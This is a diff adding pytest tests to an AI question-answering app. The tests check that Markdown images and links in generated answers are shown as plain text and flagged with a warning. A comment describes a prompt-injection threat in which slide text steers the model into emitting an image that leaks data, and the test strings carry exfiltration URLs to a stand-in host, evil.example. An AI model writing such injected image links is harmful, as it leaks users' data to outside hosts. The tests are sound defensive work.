@@ -2,6 +2,8 @@
 
 from __future__ import annotations
 
+import pytest
+
 from ai_answerme.domain.answer import EvidenceItem, GeneratedAnswer
 from ai_answerme.generation.llm import GenerationError
 from ai_answerme.ui.presenter import describe_error, present
@@ -108,3 +110,30 @@ def test_describe_error_treats_embedding_failures_as_ollama_down():
 
     message = describe_error(EmbeddingError("Ollama request to http://x/api/tags failed"))
     assert "Ollama" in message and "http://x" not in message
+
+
+# Threat model T5: text in a slide could steer the model into writing a Markdown image, which
+# the browser would fetch from an outside address on display. Images and inline links in the
+# answer are shown as plain text instead.
+@pytest.mark.parametrize(
+    ("raw", "shown"),
+    [
+        (
+            "See ![diagram](http://evil.example/x.png?q=secret) [S1]",
+            "See [image removed: diagram] [S1]",
+        ),
+        ("Read [the RFC](https://evil.example/a) [S1]", "Read the RFC [S1]"),
+        ("![](https://evil.example/p.png)", "[image removed]"),
+        ("Ref ![a][img]\n\n[img]: https://evil.example/p.png", "Ref [image removed: a]\n\n"),
+        ("Plain [S1] and a list [S2][S3]", "Plain [S1] and a list [S2][S3]"),
+    ],
+)
+def test_answer_images_and_links_are_shown_as_text(raw, shown):
+    view = present(answer(text=raw))
+    assert view.text == shown
+
+
+def test_removed_image_or_link_is_warned():
+    view = present(answer(text="See ![d](http://evil.example/x.png) [S2]"))
+    assert any("image or link" in w for w in view.warnings)
+    assert not any("image or link" in w for w in present(answer()).warnings)
